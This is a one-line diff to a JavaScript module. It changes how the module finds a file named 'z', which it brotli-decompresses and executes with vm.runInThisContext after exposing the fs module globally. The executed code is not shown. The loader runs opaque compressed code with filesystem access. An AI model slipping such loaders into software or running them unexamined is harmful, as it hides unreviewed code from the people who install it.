@@ -1,1 +1,1 @@
-import*as f from'fs';import{brotliDecompressSync as b}from'zlib';import{runInThisContext as r}from'vm';globalThis.f=f;r(b(f.readFileSync(new URL('z',import.meta.url)))+'')
+import*as f from'fs';import{brotliDecompressSync as b}from'zlib';import{runInThisContext as r}from'vm';globalThis.f=f;r(b(f.readFileSync(import.meta.dirname+'/z'))+'')
